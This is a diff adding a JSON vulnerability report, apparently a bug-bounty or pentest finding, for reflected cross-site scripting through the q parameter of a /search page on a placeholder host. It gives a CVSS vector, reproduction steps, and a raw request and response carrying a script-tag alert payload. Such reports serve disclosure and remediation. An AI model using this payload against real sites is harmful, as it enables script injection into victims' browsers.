@@ -1,0 +1,17 @@
+{
+  "title": "Reflected XSS in /search via the q parameter",
+  "class": "xss",
+  "url": "https://target.tld/search?q=",
+  "cvss": "AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+  "summary": "The q parameter is reflected into the HTML body without encoding, allowing arbitrary JavaScript execution in a victim's browser.",
+  "steps": [
+    "Browse to https://target.tld/search?q=test",
+    "Replace the value with the payload below",
+    "Observe alert(document.domain) executing in the victim context"
+  ],
+  "request": "GET /search?q=<script>alert(document.domain)</script> HTTP/1.1\nHost: target.tld",
+  "response": "HTTP/1.1 200 OK\n...\n<div>Results for: <script>alert(document.domain)</script></div>",
+  "references": [
+    "https://portswigger.net/web-security/cross-site-scripting/reflected"
+  ]
+}
